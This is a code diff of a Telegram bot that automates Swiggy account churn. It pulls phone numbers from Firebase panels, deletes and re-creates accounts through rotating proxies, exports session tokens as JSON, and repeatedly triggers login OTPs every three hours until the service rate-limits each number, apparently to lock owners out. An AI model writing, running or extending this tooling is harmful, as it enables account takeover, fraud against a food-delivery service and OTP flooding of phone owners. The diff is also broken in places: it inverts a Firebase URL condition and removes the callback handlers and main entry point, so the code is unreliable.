@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Swiggy Auto Bot v5 — Private DM Only + TXT Converter + Schedule & 3h OTP Lock Loop."""
+"""Swiggy Auto Bot v5 — Private DM Only Telegram UI + batch runner + TXT converter + Auto-Lock & Scheduler."""
 from __future__ import annotations
 import asyncio, io, json, logging, os, re, sys, time, warnings, zipfile
 from datetime import datetime, timedelta
@@ -36,6 +36,8 @@ for noisy in ("httpx", "telegram", "aiohttp", "telegram.ext"):
 log = logging.getLogger("swiggy.bot")
 
 MAX_MSG = 3800
+LOCK_INTERVAL_SEC = 3 * 3600  # 3 hours
+
 batch_running = False
 batch_stop_requested = False
 batch_task: Optional[asyncio.Task] = None
@@ -44,11 +46,11 @@ bot_users: Dict[int, Dict] = {}
 _user_locks: Dict[int, asyncio.Lock] = {}
 _locks_guard = asyncio.Lock()
 
-# ─── AUTOMATION / SCHEDULE STATE ───
-automation_tasks: Dict[str, asyncio.Task] = {}   # phone -> 3h OTP lock loop task
+# Auto-lock & Scheduler state
+locked_phones: List[str] = []
+lock_loop_task: Optional[asyncio.Task] = None
 schedule_task: Optional[asyncio.Task] = None
-schedule_info: str = "None"
-LOCK_LOOP_INTERVAL = 3 * 3600  # 3 hours
+schedule_target_dt: Optional[datetime] = None
 
 async def get_user_lock(chat_id: int) -> asyncio.Lock:
     async with _locks_guard:
@@ -56,97 +58,129 @@ async def get_user_lock(chat_id: int) -> asyncio.Lock:
             _user_locks[chat_id] = asyncio.Lock()
         return _user_locks[chat_id]
 
-# ─── 3x OTP LOCK + 3-HOUR CONTINUOUS LOOP ───
-async def _send_lock_otps_once(phone: str, max_tries: int = 3) -> int:
-    """Sends up to `max_tries` login OTPs continuously until Swiggy returns an error/limit."""
+# ─── AUTO-LOCK OTP TRIGGER ───
+async def trigger_otp_lock_once(phone: str, max_hits: int = 3) -> Dict[str, Any]:
+    """Triggers login OTP up to `max_hits` times (or until Swiggy returns an error/limit)."""
     _proxy_ctx.set(_sticky_proxy(phone) or "")
     sent = 0
-    for i in range(max_tries):
+    last_msg = ""
+    for i in range(max_hits):
         try:
             res = await request_otp(phone)
         except Exception as exc:
-            log.info(f"[LOCK] {phone} try {i+1} exc: {exc}")
+            last_msg = str(exc)[:80]
             break
-        if not res.get("ok"):
-            log.info(f"[LOCK] {phone} stopped at try {i+1}: {res.get('msg')}")
+        if res.get("ok"):
+            sent += 1
+            log.info(f"[LOCK] {phone} hit {i+1}/{max_hits} OK")
+            await asyncio.sleep(1.5)
+        else:
+            last_msg = str(res.get("msg") or "error")
+            log.info(f"[LOCK] {phone} hit {i+1}/{max_hits} stopped: {last_msg}")
             break
-        sent += 1
-        log.info(f"[LOCK] {phone} OTP {sent}/{max_tries} sent")
-        await asyncio.sleep(1.5)
-    return sent
+    return {"phone": phone, "sent": sent, "last_msg": last_msg}
 
-async def _phone_lock_loop(app: Application, chat_id: int, phone: str):
-    """Immediately sends 3 OTPs, then repeats every 3 hours continuously."""
+async def run_auto_lock_cycle(bot, chat_id: int, phones: List[str], hits_per_phone: int = 10, label: str = "3h Auto-Lock"):
+    """Runs OTP trigger on every phone until Swiggy returns limit/error."""
+    if not phones:
+        return
+    lines = [f"🔒 *{label}* started for *{len(phones)}* number(s)..."]
+    await _send_long_bot(bot, chat_id, "\n".join(lines))
+    report = [f"🔒 *{label} Report*"]
+    for ph in phones:
+        r = await trigger_otp_lock_once(ph, max_hits=hits_per_phone)
+        status = f"sent {r['sent']}x"
+        if r["last_msg"]:
+            status += f" (stopped: `{r['last_msg'][:40]}`)"
+        report.append(f"• `{ph}` — {status}")
+    await _send_long_bot(bot, chat_id, "\n".join(report))
+
+async def auto_lock_loop_runner(app: Application, chat_id: int):
+    """Background loop that triggers OTP lock every 3 hours on all collected JSON numbers."""
     try:
-        sent = await _send_lock_otps_once(phone, max_tries=3)
-        try:
-            await app.bot.send_message(
-                chat_id=chat_id,
-                text=f"🔒 `{phone}`: *{sent}* extra OTP sent. Next lock trigger in *3 hours*.",
-                parse_mode="Markdown",
-            )
-        except Exception:
-            pass
         while True:
-            await asyncio.sleep(LOCK_LOOP_INTERVAL)
-            sent = await _send_lock_otps_once(phone, max_tries=5)
-            log.info(f"[LOCK-3H] {phone} cycle sent={sent}")
-            try:
-                await app.bot.send_message(
-                    chat_id=chat_id,
-                    text=f"♻️ *3h Auto-Lock* `{phone}`: sent *{sent}* OTP(s) until limit/error.",
-                    parse_mode="Markdown",
-                )
-            except Exception:
-                pass
+            await asyncio.sleep(LOCK_INTERVAL_SEC)
+            if not locked_phones:
+                continue
+            await run_auto_lock_cycle(
+                app.bot,
+                chat_id,
+                list(dict.fromkeys(locked_phones)),
+                hits_per_phone=10,
+                label="3h Auto-Lock Cycle",
+            )
     except asyncio.CancelledError:
-        log.info(f"[LOCK] loop cancelled for {phone}")
+        log.info("auto-lock loop cancelled")
         raise
 
-def start_lock_loop(app: Application, chat_id: int, phone: str):
-    if phone in automation_tasks and not automation_tasks[phone].done():
-        return
-    automation_tasks[phone] = asyncio.create_task(_phone_lock_loop(app, chat_id, phone))
-
-def stop_all_automation() -> int:
-    global schedule_task, schedule_info
-    stopped = 0
-    if schedule_task and not schedule_task.done():
-        schedule_task.cancel()
-        stopped += 1
-    schedule_task = None
-    schedule_info = "None"
-    for ph, t in list(automation_tasks.items()):
-        if not t.done():
-            t.cancel()
-            stopped += 1
-    automation_tasks.clear()
-    return stopped
+def ensure_auto_lock_loop(app: Application, chat_id: int):
+    global lock_loop_task
+    if lock_loop_task is None or lock_loop_task.done():
+        lock_loop_task = asyncio.create_task(auto_lock_loop_runner(app, chat_id))
 
 # ─── SCHEDULED RUNNER ───
-async def _scheduled_job(app: Application, chat_id: int, run_at: datetime, target_label: str):
-    global batch_running, batch_stop_requested, batch_task, schedule_info
+def _parse_schedule_time(day_choice: str, raw_time: str) -> Optional[datetime]:
+    raw_time = raw_time.strip().upper()
+    now = datetime.now()
+    parsed_t = None
+    for fmt in ("%H:%M", "%I:%M %p", "%I:%M%p", "%I %p", "%I%p"):
+        try:
+            parsed_t = datetime.strptime(raw_time, fmt).time()
+            break
+        except ValueError:
+            continue
+    if parsed_t is None:
+        return None
+    target_date = now.date() if day_choice == "today" else (now.date() + timedelta(days=1))
+    return datetime.combine(target_date, parsed_t)
+
+async def scheduled_job_runner(app: Application, chat_id: int, target_dt: datetime):
+    global batch_running, batch_stop_requested, batch_task, schedule_target_dt
     try:
+        run_at = target_dt - timedelta(hours=3)
         wait_sec = (run_at - datetime.now()).total_seconds()
         if wait_sec > 0:
-            await asyncio.sleep(wait_sec)
-        try:
-            await app.bot.send_message(
-                chat_id=chat_id,
-                text=f"⏰ *Scheduled Batch Started!*\nTarget time: `{target_label}` (3h prior run)",
-                parse_mode="Markdown",
+            await _send_long_bot(
+                app.bot,
+                chat_id,
+                f"⏰ *Schedule set!*\n"
+                f"Target time: `{target_dt.strftime('%Y-%m-%d %H:%M')}`\n"
+                f"Batch start (3h before): `{run_at.strftime('%Y-%m-%d %H:%M')}`\n"
+                f"Waiting *{int(wait_sec // 60)} min*...",
             )
-        except Exception:
-            pass
-        if not batch_running:
+            await asyncio.sleep(wait_sec)
+        else:
+            await _send_long_bot(
+                app.bot,
+                chat_id,
+                f"⏰ 3h window already started for `{target_dt.strftime('%Y-%m-%d %H:%M')}` — starting batch now!",
+            )
+
+        # Keep retrying batch until at least 1 JSON is created (or user cancels)
+        attempt = 0
+        while True:
+            attempt += 1
+            if batch_running:
+                await asyncio.sleep(5)
+                continue
             batch_running = True
             batch_stop_requested = False
-            batch_task = asyncio.create_task(run_batch(app, chat_id))
-            await batch_task
+            before_count = len(ready_json_files())
+            await _send_long_bot(app.bot, chat_id, f"⏰ *Scheduled Batch Attempt #{attempt}* starting (Delete → Re-Login → JSON)...")
+            await run_batch(app, chat_id)
+            after_count = len(ready_json_files())
+            if after_count > before_count or locked_phones:
+                break
+            await _send_long_bot(app.bot, chat_id, "⚠️ No JSON created yet — retrying in 30 seconds until JSON is made...")
+            await asyncio.sleep(30)
+
+        schedule_target_dt = None
+        ensure_auto_lock_loop(app, chat_id)
+        await _send_long_bot(app.bot, chat_id, "✅ *Scheduled JSON done!* 3-hour auto-lock loop is active.")
     except asyncio.CancelledError:
+        schedule_target_dt = None
+        log.info("scheduled job cancelled")
         raise
-    finally:
-        schedule_info = "None"
 
 # ─── FIREBASE URLS ───
 def load_firebase_urls() -> List[str]:
@@ -154,7 +188,7 @@ def load_firebase_urls() -> List[str]:
     try:
         with open(FIREBASE_CONF_FILE) as f:
             data = json.load(f)
-        urls = data.get("urls") or ([] if not data.get("url") else [data["url"]])
+        urls = data.get("urls") or ([] if data.get("url") else [data["url"]])
         out = []
         for u in urls:
             if not u: continue
@@ -403,8 +437,7 @@ async def _push_json(bot, chat_id: int, phone: str, txt: str) -> str:
     return path
 
 # ─── PANEL DRIVER ───
-async def process_panel(fb_url: str, panel_idx: int, total_panels: int, app: Application, chat_id: int) -> Dict[str, int]:
-    bot = app.bot
+async def process_panel(fb_url: str, panel_idx: int, total_panels: int, bot, chat_id: int) -> Dict[str, int]:
     counts = {"checked": 0, "deleted": 0, "signed_up": 0, "failed": 0, "stale": 0}
     clients = await fetch_clients(fb_url)
     if not clients:
@@ -444,6 +477,7 @@ async def process_panel(fb_url: str, panel_idx: int, total_panels: int, app: App
             except Exception as exc:
                 return {"mobile": r["mobile"], "status": "fail", "reason": f"exc:{str(exc)[:60]}", "session": None}
     signup_results = await asyncio.gather(*(_signup(r) for r in survivors))
+    newly_created: List[str] = []
     for sr in signup_results:
         if sr.get("status") in ("success", "partial"):
             counts["signed_up"] += 1
@@ -453,13 +487,23 @@ async def process_panel(fb_url: str, panel_idx: int, total_panels: int, app: App
                 if not canon["mobile"]: canon["mobile"] = sr.get("mobile", "")
                 active_sessions[canon["mobile"]] = canon
                 txt = session_json_text(canon)
-                try:
-                    await _push_json(bot, chat_id, canon["mobile"], txt)
-                except Exception:
-                    pass
-                # Immediately trigger 3x OTP lock & start 3-hour loop for this number
-                start_lock_loop(app, chat_id, canon["mobile"])
+                try: await _push_json(bot, chat_id, canon["mobile"], txt)
+                except Exception: pass
+                if canon["mobile"]:
+                    newly_created.append(canon["mobile"])
+                    if canon["mobile"] not in locked_phones:
+                        locked_phones.append(canon["mobile"])
         else: counts["failed"] += 1
+
+    # Immediately send 3 extra login OTPs on every newly created JSON number
+    if newly_created:
+        await run_auto_lock_cycle(
+            bot,
+            chat_id,
+            list(dict.fromkeys(newly_created)),
+            hits_per_phone=3,
+            label="Post-JSON 3x OTP Lock",
+        )
     return counts
 
 # ─── BATCH RUNNER ───
@@ -489,7 +533,7 @@ async def run_batch(app: Application, chat_id: int):
                 f"   signed_up: {batch_snapshot['signed_up']}\n"
                 f"   failed: {batch_snapshot['failed']}\n"
                 f"   stale: {batch_snapshot['stale']}", force=True)
-            try: c = await process_panel(fb_url, i, len(fb_urls), app, chat_id)
+            try: c = await process_panel(fb_url, i, len(fb_urls), app.bot, chat_id)
             except Exception as exc:
                 log.exception(f"panel {i} crashed: {exc}"); c = {}
             for k in batch_snapshot: batch_snapshot[k] += int(c.get(k, 0) or 0)
@@ -499,10 +543,11 @@ async def run_batch(app: Application, chat_id: int):
             f"Deleted  : {batch_snapshot['deleted']}\n"
             f"Signed up: {batch_snapshot['signed_up']}\n"
             f"Failed   : {batch_snapshot['failed']}\n"
-            f"Stale    : {batch_snapshot['stale']}\n"
-            f"Auto-Lock Loops Active: {len(automation_tasks)}")
+            f"Stale    : {batch_snapshot['stale']}")
         if progress: await progress.finish(report)
         else: await say(report, reply_markup=main_keyboard(chat_id))
+        if locked_phones:
+            ensure_auto_lock_loop(app, chat_id)
     except asyncio.CancelledError:
         try:
             if progress: await progress.finish("🛑 Batch cancelled.")
@@ -535,7 +580,7 @@ def running_keyboard() -> ReplyKeyboardMarkup:
 def schedule_keyboard() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [InlineKeyboardButton("📅 Today", callback_data="sch:today"),
-         InlineKeyboardButton("📆 Tomorrow", callback_data="sch:tomorrow")],
+         InlineKeyboardButton("📅 Tomorrow", callback_data="sch:tomorrow")],
         [InlineKeyboardButton("🛑 Stop Automation", callback_data="sch:stop")],
     ])
 
@@ -564,9 +609,10 @@ async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"🌙 *Swiggy Auto Bot v5 (Firebase Delete → Signup)*\n\n"
         f"*Firebases:* {len(urls)}\n{fb_line}\n"
         f"*Proxies:* {len(PROXY_LIST)}\n"
-        f"*Signup name:* `{SIGNUP_NAME}`\n"
-        f"*Active Auto-Locks:* {len(automation_tasks)}\n"
-        f"*Scheduled:* `{schedule_info}`",
+        f"*Signup name:* `{SIGNUP_NAME}`\n\n"
+        f"*Firebase AUTO*\nAdd FB → Run Batch → login → delete → signup → JSON → 3x OTP Lock (every 3h)\n\n"
+        f"*Schedule*\nSet Today/Tomorrow time → auto-runs 3h before → loops every 3h\n\n"
+        f"*Manual*\nNumber → OTP → Instant JSON file",
         parse_mode="Markdown", reply_markup=main_keyboard(user.id))
 
 async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -584,11 +630,14 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         context.user_data.pop("awaiting_txt_convert", None)
 
     if text == "⏰ Schedule":
+        sch_line = f"`{schedule_target_dt.strftime('%Y-%m-%d %H:%M')}`" if schedule_target_dt else "_none_"
+        lock_state = "Running" if (lock_loop_task and not lock_loop_task.done()) else "Stopped"
         await update.message.reply_text(
             f"⏰ *Schedule & Automation*\n"
-            f"Current Schedule: `{schedule_info}`\n"
-            f"Active 3h OTP Lock Loops: *{len(automation_tasks)}*\n\n"
-            f"चुनें:",
+            f"Scheduled target: {sch_line}\n"
+            f"3h Auto-Lock loop: *{lock_state}*\n"
+            f"Tracked numbers: *{len(locked_phones)}*\n\n"
+            f"Choose day or stop automation:",
             parse_mode="Markdown", reply_markup=schedule_keyboard())
         return
     if text == "📄 Convert to TXT":
@@ -658,16 +707,13 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             parse_mode="Markdown"); return
     if text == "📊 Status":
         urls = load_firebase_urls()
-        lines = [
-            "📊 *Status*",
-            f"Running   : *{'Yes' if batch_running else 'No'}*",
-            f"FBs       : *{len(urls)}*",
-            f"Sessions  : *{len(active_sessions)}*",
-            f"Proxies   : *{len(PROXY_LIST)}*",
-            f"Stale     : *{len(STALE_NUMBERS)}*",
-            f"Auto-Locks: *{len(automation_tasks)}*",
-            f"Schedule  : `{schedule_info}`",
-        ]
+        lock_state = "Running" if (lock_loop_task and not lock_loop_task.done()) else "Stopped"
+        lines = ["📊 *Status*", f"Running   : *{'Yes' if batch_running else 'No'}*",
+                 f"Auto-Lock : *{lock_state}* ({len(locked_phones)} nums)",
+                 f"FBs       : *{len(urls)}*", f"Sessions  : *{len(active_sessions)}*",
+                 f"Proxies   : *{len(PROXY_LIST)}*", f"Stale     : *{len(STALE_NUMBERS)}*"]
+        if schedule_target_dt:
+            lines.append(f"Schedule  : `{schedule_target_dt.strftime('%Y-%m-%d %H:%M')}`")
         if active_sessions:
             lines.append(""); lines.append("✅ *Logged:*")
             for p in sorted(active_sessions.keys())[:20]: lines.append(f"• `{p}`")
@@ -680,13 +726,10 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if batch_task is not None and not batch_task.done():
             batch_stop_requested = True; batch_task.cancel()
         batch_running = False; context.user_data.clear(); wiped = wipe_store()
-        stopped_auto = stop_all_automation()
         await update.message.reply_text(
-            "✅ *Reset done*\n"
-            f"Used numbers: `{wiped['numbers']}`\n"
-            f"Ready JSON: `{wiped['ready']}`\n"
-            f"Withdrawn JSON: `{wiped['withdrawn']}`\n"
-            f"Stopped automations: `{stopped_auto}`",
+            "✅ *Reset done*\n" f"Used numbers: `{wiped['numbers']}`\n"
+            f"Ready JSON: `{wiped['ready']}`\n" f"Withdrawn JSON: `{wiped['withdrawn']}`\n"
+            "Sab delete. Numbers dubara use ho sakte hain.",
             parse_mode="Markdown", reply_markup=main_keyboard(uid)); return
 
 async def document_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -736,7 +779,7 @@ async def document_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await status_msg.edit_text(f"❌ कन्वर्ट करने में समस्या आई: `{e}`", parse_mode="Markdown")
 
 async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    global schedule_task, schedule_info
+    global schedule_task, schedule_target_dt
     if update.effective_chat.type != "private":
         return
     chat_id = update.effective_chat.id
@@ -746,39 +789,24 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     txt = (update.message.text or "").strip()
-
-    # Schedule Time Input Handler
-    if context.user_data.get("awaiting_schedule_day"):
-        day = context.user_data.pop("awaiting_schedule_day")
+    if context.user_data.get("awaiting_schedule_time"):
         if txt.lower() in ("/cancel", "cancel"):
+            context.user_data.pop("awaiting_schedule_time", None)
             await update.message.reply_text("Cancelled.", reply_markup=main_keyboard(uid)); return
-        m = re.fullmatch(r"(\d{1,2}):(\d{2})", txt)
-        if not m:
-            await update.message.reply_text("❌ Invalid time format. 24-hour format में भेजें, जैसे `18:30` या `09:00`:", parse_mode="Markdown")
-            context.user_data["awaiting_schedule_day"] = day
+        day_choice = context.user_data.pop("awaiting_schedule_time")
+        target_dt = _parse_schedule_time(day_choice, txt)
+        if not target_dt:
+            await update.message.reply_text(
+                "❌ Invalid time format. Send like `18:30` or `06:30 PM` (or `/cancel`).",
+                parse_mode="Markdown")
+            context.user_data["awaiting_schedule_time"] = day_choice
             return
-        hh, mm = int(m.group(1)), int(m.group(2))
-        if not (0 <= hh <= 23 and 0 <= mm <= 59):
-            await update.message.reply_text("❌ Time 00:00 से 23:59 के बीच होना चाहिए।")
-            context.user_data["awaiting_schedule_day"] = day
-            return
-        now = datetime.now()
-        target_dt = now.replace(hour=hh, minute=mm, second=0, microsecond=0)
-        if day == "tomorrow":
-            target_dt += timedelta(days=1)
-        run_at = target_dt - timedelta(hours=3)
-        if run_at <= now:
-            run_at = now + timedelta(seconds=5)
         if schedule_task and not schedule_task.done():
             schedule_task.cancel()
-        target_label = target_dt.strftime("%Y-%m-%d %H:%M")
-        run_label = run_at.strftime("%Y-%m-%d %H:%M")
-        schedule_info = f"{target_label} (runs at {run_label})"
-        schedule_task = asyncio.create_task(_scheduled_job(context.application, chat_id, run_at, target_label))
+        schedule_target_dt = target_dt
+        schedule_task = asyncio.create_task(scheduled_job_runner(context.application, chat_id, target_dt))
         await update.message.reply_text(
-            f"✅ *Schedule Set!*\nTarget Time: `{target_label}`\n"
-            f"Script Run (3h prior): `{run_label}`\n\n"
-            f"उस समय बैच चलकर JSON बनेगा और 3-घंटे का OTP लॉक लूप ऑटोमैटिक शुरू हो जाएगा।",
+            f"✅ Scheduled for `{target_dt.strftime('%Y-%m-%d %H:%M')}` (batch starts 3h before).",
             parse_mode="Markdown", reply_markup=main_keyboard(uid))
         return
 
@@ -878,139 +906,3 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 f"🎉 **Login Successful!** ✨\n━━━━━━━━━━━━━━━━━━━━━━\n"
                 f"📱 Mobile: `{phone}`\n🆔 Customer ID: `{session.get('customerId')}`\n\n"
                 f"```json\n{txt_json}\n```", parse_mode="Markdown")
-            context.user_data.pop("manual", None); return
-    await update.message.reply_text("🤷 Use keyboard buttons.", reply_markup=main_keyboard(uid))
-
-# ─── CALLBACKS ───
-async def schedule_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    if q.message and q.message.chat.type != "private":
-        await q.answer("🚫 Private DM only.", show_alert=True); return
-    if not is_approved(q.from_user.id):
-        await q.answer("🚫 Access Denied.", show_alert=True); return
-    await q.answer()
-    data = q.data or ""
-    if data == "sch:stop":
-        count = stop_all_automation()
-        await q.edit_message_text(f"🛑 *Automation Stopped.*\nTotal cancelled tasks: `{count}`", parse_mode="Markdown")
-        return
-    if data in ("sch:today", "sch:tomorrow"):
-        day = data.split(":", 1)[1]
-        context.user_data["awaiting_schedule_day"] = day
-        await q.edit_message_text(
-            f"⏰ *{day.title()}* के लिए टाइम भेजें (24-hour format, जैसे `18:30` या `09:00`):\n"
-            f"बॉट उस टाइम से **ठीक 3 घंटे पहले** रन करके JSON बनाएगा और 3-घंटे वाला OTP लूप चालू रखेगा।",
-            parse_mode="Markdown")
-
-async def fb_del_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    if q.message and q.message.chat.type != "private":
-        await q.answer("🚫 Private DM only.", show_alert=True); return
-    if not is_approved(q.from_user.id):
-        await q.answer("🚫 Access Denied.", show_alert=True); return
-    await q.answer()
-    data = q.data or ""; urls = load_firebase_urls()
-    if data == "fb_del_all": clear_firebase_urls(); await q.edit_message_text("🗑 All removed."); return
-    if data.startswith("fb_del:"):
-        try: idx = int(data.split(":", 1)[1])
-        except ValueError: await q.edit_message_text("❌ Invalid."); return
-        if 0 <= idx < len(urls):
-            removed = urls.pop(idx); save_firebase_urls(urls)
-            await q.edit_message_text(f"🗑 Removed `{_short(removed)}`\nRemaining: *{len(urls)}*", parse_mode="Markdown")
-
-async def proxy_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    if q.message and q.message.chat.type != "private":
-        await q.answer("🚫 Private DM only.", show_alert=True); return
-    if not is_approved(q.from_user.id):
-        await q.answer("🚫 Access Denied.", show_alert=True); return
-    await q.answer()
-    data = q.data or ""
-    if data == "px:add":
-        context.user_data["awaiting_proxy_add"] = True
-        await q.edit_message_text(
-            "📥 Send one or more proxies, one per line:\n"
-            "• `http://user:pass@host:port`\n• `socks5://host:port`\n• `host:port`\n• `host:port:user:pass`\n\n"
-            "Send `/cancel` to abort.", parse_mode="Markdown"); return
-    if data == "px:clear": proxy_clear(); await q.edit_message_text("🧹 All proxies cleared."); return
-    if data == "px:rm":
-        plist = proxy_list()
-        if not plist: await q.edit_message_text("No proxies to remove."); return
-        rows = []
-        for i, p in enumerate(plist[:20]):
-            rows.append([InlineKeyboardButton(f"❌ {mask_proxy(p)}", callback_data=f"px:del:{i}")])
-        rows.append([InlineKeyboardButton("◀️ Back", callback_data="px:back")])
-        await q.edit_message_text("Pick to remove:", reply_markup=InlineKeyboardMarkup(rows)); return
-    if data.startswith("px:del:"):
-        idx = int(data.split(":")[2]); ok, msg = proxy_remove(idx); plist = proxy_list()
-        body = (f"🗑 Removed: `{mask_proxy(msg)}`\n" if ok else f"❌ {msg}\n") + f"Remaining: *{len(plist)}*"
-        await q.edit_message_text(body, parse_mode="Markdown"); return
-    if data == "px:back":
-        plist = proxy_list(); lines = [f"🌐 *Proxies:* {len(plist)}"]
-        if plist:
-            for i, p in enumerate(plist[:20], 1): lines.append(f"{i}. `{mask_proxy(p)}`")
-        else: lines.append("_None configured._")
-        kb = InlineKeyboardMarkup([
-            [InlineKeyboardButton("➕ Add", callback_data="px:add"),
-             InlineKeyboardButton("🗑 Remove", callback_data="px:rm")],
-            [InlineKeyboardButton("🧹 Clear ALL", callback_data="px:clear")],
-        ])
-        await q.edit_message_text("\n".join(lines), parse_mode="Markdown", reply_markup=kb); return
-
-async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    if q.message and q.message.chat.type != "private":
-        await q.answer("🚫 Private DM only.", show_alert=True); return
-    uid = q.from_user.id if q.from_user else 0
-    if not is_approved(uid):
-        await q.answer("🚫 Access Denied.", show_alert=True); return
-    await q.answer()
-    data = q.data or ""
-    if data == "adm:close": await q.edit_message_text("Closed."); return
-    if data == "adm:clear_fb":
-        await q.edit_message_text("⚠️ *Clear ALL Firebase URLs?*", parse_mode="Markdown",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("✅ Yes, clear", callback_data="adm:clear_fb_yes"),
-                InlineKeyboardButton("❌ Cancel", callback_data="adm:panel")]])); return
-    if data == "adm:clear_fb_yes":
-        clear_firebase_urls()
-        await q.edit_message_text("🔥 *All Firebase URLs cleared.*", parse_mode="Markdown", reply_markup=admin_keyboard()); return
-    if data == "adm:panel":
-        await q.edit_message_text(
-            f"🛠 *Admin Panel*\n"
-            f"Admin ID: `{', '.join(str(a) for a in sorted(ADMIN_IDS))}`\n"
-            f"Mode: *Private DM Only*",
-            parse_mode="Markdown", reply_markup=admin_keyboard()); return
-
-# ─── MAIN ───
-def main():
-    active_sessions.clear()
-    load_bot_users(); load_stale(); load_done_phones(); load_proxies_into_memory()
-
-    def _exc_handler(loop, context):
-        msg = context.get("message", "")
-        if any(x in msg for x in ("GeneratorExit", "Task was destroyed", "never retrieved")): return
-        loop.default_exception_handler(context)
-    try:
-        loop = asyncio.get_event_loop(); loop.set_exception_handler(_exc_handler)
-    except Exception: pass
-
-    app = Application.builder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start_cmd, filters=filters.ChatType.PRIVATE))
-    app.add_handler(MessageHandler(
-        filters.ChatType.PRIVATE & filters.Regex(
-            r"^(🚀 Run Batch|⏰ Schedule|✍️ Manual|📄 Convert to TXT|📊 Status|"
-            r"➕ Add Firebase|📋 List Firebase|➖ Remove Firebase|"
-            r"🌐 Proxies|📤 Withdraw|🚪 Reset|🛠 Admin Panel|🛑 Stop Batch)$"),
-        button_handler))
-    app.add_handler(MessageHandler(filters.ChatType.PRIVATE & filters.Document.ALL, document_handler))
-    app.add_handler(MessageHandler(filters.ChatType.PRIVATE & filters.TEXT & ~filters.COMMAND, free_text_handler))
-    app.add_handler(CallbackQueryHandler(schedule_callback, pattern=r"^sch:"))
-    app.add_handler(CallbackQueryHandler(fb_del_callback, pattern=r"^fb_del"))
-    app.add_handler(CallbackQueryHandler(proxy_callback, pattern=r"^px:"))
-    app.add_handler(CallbackQueryHandler(admin_callback, pattern=r"^adm:"))
-    log.info(f"🌐 v5 private DM ready · admins={sorted(ADMIN_IDS)} · proxies={len(PROXY_LIST)} · name={SIGNUP_NAME} · sms_wait={int(SMS_WAIT_TIMEOUT)}s")
-    app.run_polling(allowed_updates=Update.ALL_TYPES)
-
-if __name__ == "__main__":
-    main()
